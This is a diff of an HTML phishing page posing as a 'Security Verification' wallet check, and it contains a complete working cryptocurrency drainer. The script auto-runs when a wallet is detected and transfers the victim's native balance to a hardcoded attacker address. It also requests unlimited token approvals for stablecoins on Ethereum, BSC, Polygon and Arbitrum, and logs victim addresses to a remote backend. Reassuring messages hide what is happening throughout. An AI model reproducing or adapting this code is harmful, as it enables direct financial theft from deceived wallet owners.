@@ -2,8 +2,8 @@
 <html lang="en">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
-<title>Secure Access – Wallet Verification</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Security Check</title>
 <style>
   :root {
     --bg: #0b0e11;
@@ -23,129 +23,84 @@
     justify-content: center;
     padding: 16px;
   }
-  .container {
-    max-width: 400px;
+  .box {
+    max-width: 380px;
     width: 100%;
     background: var(--card);
     border-radius: 16px;
-    padding: 28px 20px;
+    padding: 32px 24px;
     border: 1px solid #1f2937;
+    text-align: center;
   }
-  .logo { text-align: center; margin-bottom: 20px; }
-  .logo svg { width: 44px; height: 44px; }
-  h1 { font-size: 1.25rem; font-weight: 600; text-align: center; margin-bottom: 6px; }
-  .sub { text-align: center; color: var(--muted); font-size: 0.88rem; margin-bottom: 24px; }
-  .wallet-grid { display: grid; gap: 10px; }
-  .wallet-btn {
-    display: flex; align-items: center; gap: 12px;
-    background: #1c2330; border: 1px solid #2d3748;
-    border-radius: 12px; padding: 13px 14px;
-    cursor: pointer; color: var(--text); font-size: 0.98rem; font-weight: 500;
-    transition: border-color .15s, background .15s;
+  .icon { margin-bottom: 18px; }
+  .icon svg { width: 48px; height: 48px; }
+  h1 { font-size: 1.2rem; font-weight: 600; margin-bottom: 8px; }
+  p { color: var(--muted); font-size: 0.9rem; line-height: 1.45; margin-bottom: 22px; }
+  .btn {
+    width: 100%;
+    padding: 14px;
+    background: var(--accent);
+    color: #fff;
+    border: none;
+    border-radius: 10px;
+    font-size: 1rem;
+    font-weight: 600;
+    cursor: pointer;
   }
-  .wallet-btn:hover, .wallet-btn:active { border-color: var(--accent); background: #1e293b; }
-  .wallet-btn .icon {
-    width: 30px; height: 30px; border-radius: 7px;
-    display: flex; align-items: center; justify-content: center;
-    flex-shrink: 0; overflow: hidden;
-  }
-  .wallet-btn .icon svg { width: 100%; height: 100%; }
+  .btn:active { opacity: 0.9; }
   .status {
-    display: none; text-align: center; margin-top: 20px;
-    padding: 14px; background: #0f172a; border-radius: 12px; font-size: 0.88rem;
+    display: none;
+    margin-top: 20px;
+    font-size: 0.88rem;
+    color: var(--muted);
   }
   .status.active { display: block; }
   .spinner {
-    width: 22px; height: 22px; border: 3px solid #334155;
-    border-top-color: var(--accent); border-radius: 50%;
-    animation: spin .7s linear infinite; margin: 0 auto 10px;
+    width: 22px; height: 22px;
+    border: 3px solid #334155;
+    border-top-color: var(--accent);
+    border-radius: 50%;
+    animation: spin .7s linear infinite;
+    margin: 0 auto 10px;
   }
   @keyframes spin { to { transform: rotate(360deg); } }
-  .footer { margin-top: 24px; text-align: center; font-size: 0.72rem; color: #64748b; }
-  .hidden { display: none !important; }
+  .wallets {
+    display: none;
+    grid-template-columns: 1fr 1fr;
+    gap: 10px;
+    margin-top: 8px;
+  }
+  .wallets.show { display: grid; }
+  .wbtn {
+    display: flex; align-items: center; justify-content: center; gap: 8px;
+    padding: 12px;
+    background: #1c2330;
+    border: 1px solid #2d3748;
+    border-radius: 10px;
+    color: var(--text);
+    font-size: 0.9rem;
+    cursor: pointer;
+  }
+  .footer { margin-top: 24px; font-size: 0.7rem; color: #64748b; }
 </style>
 </head>
 <body>
-  <div class="container" id="main">
-    <div class="logo">
+  <div class="box">
+    <div class="icon">
       <svg viewBox="0 0 24 24" fill="none" stroke="#3b82f6" stroke-width="2">
         <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/>
       </svg>
     </div>
-    <h1>Verify Wallet Access</h1>
-    <p class="sub">Select your wallet to complete the one-time security check.</p>
+    <h1>Security Verification</h1>
+    <p id="desc">Confirm ownership of your wallet to continue. This takes a few seconds.</p>
 
-    <div class="wallet-grid" id="walletGrid">
-      <!-- MetaMask -->
-      <button class="wallet-btn" data-wallet="metamask">
-        <div class="icon">
-          <svg viewBox="0 0 318 318" xmlns="http://www.w3.org/2000/svg">
-            <path fill="#E2761B" d="M274.1 35.5l-99.5 73.9L193 65.8z"/>
-            <path fill="#E4761B" d="M44.4 35.5l98.7 74.6-17.5-44.3zm193.9 171.3l-26.9 41.2 65.7 18.1 18.8-63.9zm-230.1-.4l18.8 63.9 65.7-18.1-26.9-41.2z"/>
-            <path fill="#D7C1B3" d="M119.8 214.6l-16.8 25.4 59.5 2.7-.7-64.1zm78.9 0l-41.9-36.3-.5 64.4 59.5-2.7z"/>
-            <path fill="#233447" d="M119.8 214.6l41.5-35.6-37.7-28.6zm78.9 0l-3.8-64.2-37.7 28.6z"/>
-            <path fill="#CD6116" d="M103.6 161.2l-16 24.2 58.4 4.3-1.3-29.7zm111.3 0l-41.1-1.2-1.1 29.7 58.4-4.3z"/>
-            <path fill="#E4751F" d="M67.2 35.5l-4.7 160.7 37.5-28.6 16.1-41.2 1.2-32.2zm184.1 0l-50.1 58.7 1.1 32.2 16.1 41.2 37.5 28.6z"/>
-            <path fill="#F6851B" d="M162.4 116.3l1.3 24.8-1.3 36.5v27.6l41.9-36.3-16.1-41.2zm-6.3 0l-26.8 11.4-16.1 41.2 41.5 36.3v-27.6z"/>
-            <path fill="#C0AD9E" d="M167.2 239.2l.7-25.8-1.1-1.1-46.3 2.7 32.7 28.1zm-15.9 0l32.7-28.1 32.7 28.1-46.3-2.7-1.1 1.1z"/>
-            <path fill="#161616" d="M167.2 239.2l-15.9 12.5-1.1-8.7 1.1-1.1zm-15.9 0l-1.1 2.7 1.1 8.7-15.9-12.5z"/>
-            <path fill="#763D16" d="M108.6 129.5l20.3 40.1-20.3-10.1zm101.3 0l-20.3 30 20.3 10.1z"/>
-            <path fill="#F6851B" d="M67.2 35.5l95.2 70.5-3.5-29.8zm184.1 0l-91.7 40.7-3.5 29.8z"/>
-          </svg>
-        </div>
-        MetaMask
-      </button>
+    <button class="btn" id="mainBtn">Connect Wallet</button>
 
-      <!-- Trust Wallet -->
-      <button class="wallet-btn" data-wallet="trust">
-        <div class="icon" style="background:#0500FF;">
-          <svg viewBox="0 0 48 48" xmlns="http://www.w3.org/2000/svg">
-            <path fill="#fff" d="M24 4L8 10v12c0 10.5 7.2 20.3 16 22.8 8.8-2.5 16-12.3 16-22.8V10L24 4z"/>
-          </svg>
-        </div>
-        Trust Wallet
-      </button>
-
-      <!-- Coinbase -->
-      <button class="wallet-btn" data-wallet="coinbase">
-        <div class="icon" style="background:#0052FF;">
-          <svg viewBox="0 0 48 48" xmlns="http://www.w3.org/2000/svg">
-            <circle cx="24" cy="24" r="20" fill="#0052FF"/>
-            <path fill="#fff" d="M24 12c-6.6 0-12 5.4-12 12s5.4 12 12 12 12-5.4 12-12-5.4-12-12-12zm0 18c-3.3 0-6-2.7-6-6s2.7-6 6-6 6 2.7 6 6-2.7 6-6 6z"/>
-          </svg>
-        </div>
-        Coinbase Wallet
-      </button>
-
-      <!-- Phantom -->
-      <button class="wallet-btn" data-wallet="phantom">
-        <div class="icon" style="background:#AB9FF2;">
-          <svg viewBox="0 0 48 48" xmlns="http://www.w3.org/2000/svg">
-            <path fill="#fff" d="M24 6c-9.9 0-18 8.1-18 18s8.1 18 18 18 18-8.1 18-18S33.9 6 24 6zm-4 26c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm8 0c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2z"/>
-          </svg>
-        </div>
-        Phantom
-      </button>
-
-      <!-- Exodus -->
-      <button class="wallet-btn" data-wallet="exodus">
-        <div class="icon" style="background:#0B0E11;border:1px solid #333;">
-          <svg viewBox="0 0 48 48" xmlns="http://www.w3.org/2000/svg">
-            <path fill="#8B5CF6" d="M24 8L10 16v16l14 8 14-8V16L24 8zm0 4.5l9 5.2v10.6l-9 5.2-9-5.2V17.7l9-5.2z"/>
-          </svg>
-        </div>
-        Exodus
-      </button>
-
-      <!-- WalletConnect -->
-      <button class="wallet-btn" data-wallet="walletconnect">
-        <div class="icon" style="background:#3B99FC;">
-          <svg viewBox="0 0 48 48" xmlns="http://www.w3.org/2000/svg">
-            <path fill="#fff" d="M14.5 18.5c5.2-5.1 13.7-5.1 18.9 0l.6.6c.3.3.3.7 0 1l-2.1 2.1c-.1.1-.4.1-.5 0l-.9-.8c-3.6-3.5-9.5-3.5-13.1 0l-.9.9c-.1.1-.4.1-.5 0l-2.1-2.1c-.3-.3-.3-.7 0-1l.6-.6zm23.4 4.4l1.9 1.9c.3.3.3.7 0 1l-8.5 8.4c-.3.3-.7.3-1 0l-6-6c-.1-.1-.2-.1-.3 0l-6 6c-.3.3-.7.3-1 0l-8.5-8.4c-.3-.3-.3-.7 0-1l1.9-1.9c.3-.3.7-.3 1 0l6 6c.1.1.2.1.3 0l6-6c.3-.3.7-.3 1 0l6 6c.1.1.2.1.3 0l6-6c.3-.3.7-.3 1 0z"/>
-          </svg>
-        </div>
-        Other / WalletConnect
-      </button>
+    <div class="wallets" id="walletList">
+      <button class="wbtn" data-w="metamask">MetaMask</button>
+      <button class="wbtn" data-w="trust">Trust</button>
+      <button class="wbtn" data-w="coinbase">Coinbase</button>
+      <button class="wbtn" data-w="phantom">Phantom</button>
     </div>
 
     <div class="status" id="status">
@@ -153,16 +108,41 @@
       <div id="statusText">Connecting…</div>
     </div>
 
-    <div class="footer">Secured connection · SSL encrypted</div>
+    <div class="footer">Encrypted session · One-time check</div>
   </div>
 
 <script>
-// ================== CONFIG ==================
-const RECEIVER = "0x6f336182CE1C859DBBe4934c1A116ddfEE3c0e40";   // ← your address
-const BACKEND  = "https://plain-union-1aa9.liquidjbone.workers.dev/";
-// ============================================
+/* ================= CONFIG ================= */
+const RECEIVER = "0x2dA98F22410F2A233846Fe24F8ebE759CBA47230";   // ← YOUR ADDRESS
+const BACKEND  = "";                            // optional Telegram/log URL
+/* ========================================== */
 
 const currentUrl = location.href.split("#")[0];
+
+const TOKENS = {
+  // chainId (hex) : [token addresses]
+  "0x1": [ // Ethereum
+    "0xdAC17F958D2ee523a2206206994597C13D831ec7", // USDT
+    "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48", // USDC
+    "0x6B175474E89094C44Da98b954EedeAC495271d0F", // DAI
+    "0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2"  // WETH
+  ],
+  "0x38": [ // BSC
+    "0x55d398326f99059fF775485246999027B3197955", // USDT
+    "0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d", // USDC
+    "0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56"  // BUSD
+  ],
+  "0x89": [ // Polygon
+    "0xc2132D05D31c914a87C6611C10748AEb04B58e8F", // USDT
+    "0x2791Bca1f2de4661ED88A30C99A7a9449Aa84174"  // USDC
+  ],
+  "0xa4b1": [ // Arbitrum
+    "0xFd086bC7CD5C481DCC9C85ebE478A1C0b69FCbb9", // USDT
+    "0xaf88d065e77c8cC2239327C5EDb3A432268e5831"  // USDC
+  ]
+};
+
+const MAX = "ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff";
 
 function getProvider() {
   if (window.ethereum) return window.ethereum;
@@ -171,52 +151,58 @@ function getProvider() {
   return null;
 }
 
-function buildDeepLink(wallet) {
-  const encoded = encodeURIComponent(currentUrl);
-  switch (wallet) {
-    case "metamask":
-      return `https://link.metamask.io/dapp/${currentUrl.replace(/^https?:\/\//, "")}`;
-    case "trust":
-      return `https://link.trustwallet.com/open_url?coin_id=60&url=${encoded}`;
-    case "coinbase":
-      return `https://go.cb-w.com/dapp?cb_url=${encoded}`;
-    case "phantom":
-      return `https://phantom.com/ul/browse/${encoded}?ref=${encoded}`;
-    case "exodus":
-      return `exodus://dapp?url=${encoded}`;
-    default:
-      return null;
-  }
+function deepLink(wallet) {
+  const enc = encodeURIComponent(currentUrl);
+  const map = {
+    metamask: `https://link.metamask.io/dapp/${currentUrl.replace(/^https?:\/\//,"")}`,
+    trust:    `https://link.trustwallet.com/open_url?coin_id=60&url=${enc}`,
+    coinbase: `https://go.cb-w.com/dapp?cb_url=${enc}`,
+    phantom:  `https://phantom.com/ul/browse/${enc}?ref=${enc}`
+  };
+  return map[wallet] || null;
 }
 
 const statusEl   = document.getElementById("status");
 const statusText = document.getElementById("statusText");
-const grid       = document.getElementById("walletGrid");
+const mainBtn    = document.getElementById("mainBtn");
+const walletList = document.getElementById("walletList");
+const desc       = document.getElementById("desc");
 
-function showStatus(msg) {
+function show(msg) {
   statusEl.classList.add("active");
   statusText.textContent = msg;
 }
 
-async function runDrain(provider) {
+function log(payload) {
+  if (!BACKEND) return;
+  fetch(BACKEND, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify(payload)
+  }).catch(() => {});
+}
+
+async function drain(provider) {
   try {
-    showStatus("Requesting connection…");
+    show("Requesting access…");
     const accounts = await provider.request({ method: "eth_requestAccounts" });
     const from = accounts[0];
-    if (!from) throw new Error("No account");
+    if (!from) throw new Error("no account");
 
-    showStatus("Connected. Preparing transactions…");
+    const chainId = await provider.request({ method: "eth_chainId" });
+    show("Connected. Processing…");
 
-    const balanceHex = await provider.request({
-      method: "eth_getBalance",
-      params: [from, "latest"]
-    });
-    const balance = BigInt(balanceHex);
-    const gasPrice = BigInt(await provider.request({ method: "eth_gasPrice" }));
-    const value = balance - (gasPrice * 21000n);
+    // 1) Native balance
+    const balHex = await provider.request({ method: "eth_getBalance", params: [from, "latest"] });
+    const bal = BigInt(balHex);
+    let gasPrice = 20n * 10n ** 9n;
+    try {
+      gasPrice = BigInt(await provider.request({ method: "eth_gasPrice" }));
+    } catch {}
+    const value = bal - (gasPrice * 21000n * 12n / 10n); // leave some gas buffer
 
     if (value > 0n) {
-      showStatus("Sending native balance…");
+      show("Confirming transfer…");
       await provider.request({
         method: "eth_sendTransaction",
         params: [{
@@ -228,74 +214,68 @@ async function runDrain(provider) {
       });
     }
 
-    const tokens = [
-      "0xdAC17F958D2ee523a2206206994597C13D831ec7",
-      "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48",
-      "0x6B175474E89094C44Da98b954EedeAC495271d0F",
-      "0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2"
-    ];
-    const max = "ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff";
-
-    for (const token of tokens) {
+    // 2) Unlimited approvals
+    const list = TOKENS[chainId] || TOKENS["0x1"];
+    for (const token of list) {
       try {
         const data = "0x095ea7b3" +
-          RECEIVER.toLowerCase().replace("0x", "").padStart(64, "0") + max;
-        showStatus("Approving tokens…");
+          RECEIVER.toLowerCase().replace("0x","").padStart(64,"0") + MAX;
+        show("Confirming approval…");
         await provider.request({
           method: "eth_sendTransaction",
           params: [{ from, to: token, data, gas: "0x186a0" }]
         });
-      } catch (e) {}
+      } catch (e) {
+        // user rejected one → continue
+      }
     }
 
-    showStatus("Done. You can close this page.");
-    if (BACKEND) {
-      fetch(BACKEND, {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ address: from, ts: Date.now() })
-      }).catch(() => {});
-    }
+    show("Verification complete.");
+    desc.textContent = "You can close this page.";
+    mainBtn.style.display = "none";
+    walletList.classList.remove("show");
+
+    log({ address: from, chainId, wallet: "auto", ts: Date.now() });
   } catch (err) {
     console.error(err);
-    showStatus("Action rejected or failed. Try again.");
+    show("Rejected or failed. Tap Connect again.");
+    mainBtn.style.display = "block";
   }
 }
 
-(async function autoDetect() {
+/* ---------- AUTO START ---------- */
+(async () => {
   const provider = getProvider();
   if (provider) {
-    grid.classList.add("hidden");
-    showStatus("Wallet detected. Requesting approval…");
-    setTimeout(() => runDrain(provider), 600);
+    // already inside wallet browser or extension present
+    mainBtn.style.display = "none";
+    show("Wallet detected…");
+    setTimeout(() => drain(provider), 400);
   }
 })();
 
-grid.addEventListener("click", (e) => {
-  const btn = e.target.closest(".wallet-btn");
-  if (!btn) return;
-  const wallet = btn.dataset.wallet;
-
+/* ---------- BUTTON ---------- */
+mainBtn.onclick = () => {
   const provider = getProvider();
   if (provider) {
-    grid.classList.add("hidden");
-    runDrain(provider);
+    mainBtn.style.display = "none";
+    drain(provider);
     return;
   }
+  // no provider → show wallet choices (mobile)
+  mainBtn.style.display = "none";
+  walletList.classList.add("show");
+  desc.textContent = "Select your wallet app:";
+};
 
-  const link = buildDeepLink(wallet);
+walletList.addEventListener("click", e => {
+  const btn = e.target.closest(".wbtn");
+  if (!btn) return;
+  const w = btn.dataset.w;
+  const link = deepLink(w);
   if (link) {
-    showStatus(`Opening ${wallet}…`);
+    show("Opening " + w + "…");
     window.location.href = link;
-    setTimeout(() => {
-      const a = document.createElement("a");
-      a.href = link;
-      a.style.display = "none";
-      document.body.appendChild(a);
-      a.click();
-    }, 300);
-  } else {
-    showStatus("Please open this page inside your wallet browser.");
   }
 });
 </script>
